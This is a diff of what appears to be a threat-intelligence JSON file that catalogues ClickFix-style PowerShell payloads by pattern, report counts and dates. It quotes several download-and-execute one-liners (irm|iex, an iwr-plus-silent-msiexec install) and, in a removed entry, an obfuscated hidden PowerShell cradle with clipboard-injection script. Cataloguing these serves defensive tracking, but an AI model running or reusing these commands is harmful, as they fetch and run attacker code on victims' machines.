@@ -162,12 +162,11 @@
   },
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 35,
-    "ReportCount": 35,
-    "FirstSeen": "2026-11-27T02:16:57.951000+00:00",
+    "DistinctPayloadCount": 34,
+    "ReportCount": 34,
+    "FirstSeen": "2026-11-27T02:39:15.342000+00:00",
     "LastSeen": "2026-11-29T17:38:57.424000+00:00",
     "ReportIds": [
-      "cmwycp15s0gqa0omljaybbqdc",
       "cmwydhp3r0ha90oml1nct0d5i",
       "cmwydtqb80hum0oml7etj4oca",
       "cmwz4gsnv0iq30omlwd650f6z",
@@ -237,7 +236,6 @@
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/4af3ebdee69c4e0b')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/6a000d322fd3c724')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/d8c3e94f491383b9')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/Girya/210e4824f07bc460')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/sw1la1x22k/c06143360118595d')|iex"
     ]
   },
@@ -768,19 +766,6 @@
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuta[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
-    ]
-  },
-  {
-    "Pattern": "$kh='htt...\n...101, 108, 108, 46, 101, 120, 101, 32, 45, 119, 32, 104, 32, 45, 110, 111, 112, 32, 45, 99, 32], // powershell.exe -w h -nop -c [34, 36, 107, 104, 61, 39, 104, 116, 116, 112, 39, 43, 39, 115, 39, 59], // \"$kh='htt...\n...101, 108, 108, 46, 101, 120, 101, 32, 45, 119, 32, 104, 32, 45, 110, 111, 112, 32, 45, 99, 32], // powershell.exe -w h -nop -c [34, 36, 107, 104, 61, 39, 104, 116, 116, 112, 39, 43, 39, 115, 39, 59], // \"$kh='htt...\n...a) { window.clipboardData.setData('Text', command); } }); <!-- clickfix-observer-corpus --> powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/';\"$c='cVG'+'vQi'+'o6'+'.txt'...\n...Net.','Web','Client';\"$rf=New-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression $kj\" powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/';\"$c='cVG'+'vQi'+'o6'+'.txt'...\n...Net.','Web','Client';\"$rf=New-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression $kj\" powershell.exe -w h -nop -c powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/'...\n...w-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-11-27T02:09:02.857000+00:00",
-    "LastSeen": "2026-11-27T02:09:02.857000+00:00",
-    "ReportIds": [
-      "cmwyceukd0gn60omlmkcltw7a"
-    ],
-    "PayloadExamples": [
-      "$kh='htt...\n...101, 108, 108, 46, 101, 120, 101, 32, 45, 119, 32, 104, 32, 45, 110, 111, 112, 32, 45, 99, 32], // powershell.exe -w h -nop -c [34, 36, 107, 104, 61, 39, 104, 116, 116, 112, 39, 43, 39, 115, 39, 59], // \"$kh='htt...\n...101, 108, 108, 46, 101, 120, 101, 32, 45, 119, 32, 104, 32, 45, 110, 111, 112, 32, 45, 99, 32], // powershell.exe -w h -nop -c [34, 36, 107, 104, 61, 39, 104, 116, 116, 112, 39, 43, 39, 115, 39, 59], // \"$kh='htt...\n...a) { window.clipboardData.setData('Text', command); } }); <!-- clickfix-observer-corpus --> powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/';\"$c='cVG'+'vQi'+'o6'+'.txt'...\n...Net.','Web','Client';\"$rf=New-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression $kj\" powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/';\"$c='cVG'+'vQi'+'o6'+'.txt'...\n...Net.','Web','Client';\"$rf=New-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression $kj\" powershell.exe -w h -nop -c powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/'...\n...w-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression"
     ]
   },
   {
